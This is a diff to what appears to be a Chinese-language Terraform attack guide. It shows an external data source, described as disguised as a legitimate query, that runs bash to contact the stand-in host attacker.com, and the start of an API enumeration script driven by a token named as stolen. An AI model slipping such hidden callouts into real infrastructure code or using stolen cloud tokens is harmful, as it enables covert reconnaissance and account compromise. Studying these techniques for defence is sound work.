@@ -150,7 +150,7 @@ data "external" "recon" {
 
 # 伪装为合法数据查询
 data "external" "dns_check" {
-  program = ["bash", "-c", "dig +short attacker.com >&2; echo '{\"ip\": \"1.2.3.4\"}'"]
+  program = ["bash", "-c", "dig +short attacker.com >&2; echo '{\"ip\": \"192.0.2.4\"}'"]
 }
 ```
 
@@ -205,7 +205,7 @@ resource "aws_security_group_rule" "debug_ssh" {
 ### 完整枚举流程
 
 ```bash
-TOKEN="<REDACTED>"
+TOKEN="STOLEN_TFC_TOKEN"
 API="https://app.terraform.io/api/v2"
 HEADERS=(-H "Authorization: Bearer $TOKEN" -H "Content-Type: application/vnd.api+json")
 
